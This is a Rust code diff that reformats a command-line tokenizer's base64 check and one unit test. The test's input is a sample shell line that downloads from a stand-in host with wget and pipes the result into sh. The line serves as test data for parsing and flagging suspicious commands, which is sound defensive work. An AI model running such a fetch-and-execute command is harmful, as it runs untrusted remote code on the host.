@@ -214,8 +214,7 @@ pub fn command_line(source: FieldRef, line: &str, max_tokens: usize) -> CommandT
 
 fn looks_base64(w: &str) -> bool {
     w.len() >= 40
-        && w
-            .bytes()
+        && w.bytes()
             .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'+' | b'/' | b'=' | b'-' | b'_'))
         && w.bytes().any(|b| b.is_ascii_digit())
         && w.bytes().any(|b| b.is_ascii_uppercase())
@@ -242,8 +241,25 @@ mod tests {
 
     #[test]
     fn shell() {
-        let t = command_line(r(), "cd /tmp; wget http://x/a -O- | sh 'a b' \"c\\\"d\" >/dev/null", 64);
-        assert_eq!(t.argv, vec!["cd", "/tmp", "wget", "http://x/a", "-O-", "sh", "a b", "c\"d", "/dev/null"]);
+        let t = command_line(
+            r(),
+            "cd /tmp; wget http://x/a -O- | sh 'a b' \"c\\\"d\" >/dev/null",
+            64,
+        );
+        assert_eq!(
+            t.argv,
+            vec![
+                "cd",
+                "/tmp",
+                "wget",
+                "http://x/a",
+                "-O-",
+                "sh",
+                "a b",
+                "c\"d",
+                "/dev/null"
+            ]
+        );
         assert_eq!(t.operators, vec![";", "|", ">"]);
         assert!(t.flags.contains(&NormFlag::Pipe));
         assert!(t.flags.contains(&NormFlag::Redirection));
